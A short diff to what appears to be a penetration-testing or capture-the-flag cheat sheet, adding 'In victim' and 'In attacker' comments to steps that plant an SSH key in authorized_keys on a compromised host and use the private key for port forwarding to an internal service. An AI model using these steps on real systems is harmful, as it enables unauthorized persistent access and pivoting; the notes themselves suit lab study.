@@ -11,13 +11,14 @@ scp file.txt remote_username@10.10.0.2:/remote/directory
 
 ### Generate SSH shell and use port forward
 ```
+# In victim
 ssh-keygen -t rsa
 
 cat id_rsa.pub > authorized_keys
 
 chmod 600 authorized_keys
 
-# copy and create the private key to id_rsa
+# In attacker, copy and create the private key to id_rsa
 
 ssh patrick@10.129.136.15 -L 8080:127.0.0.1:8086 -i id_rsa
 
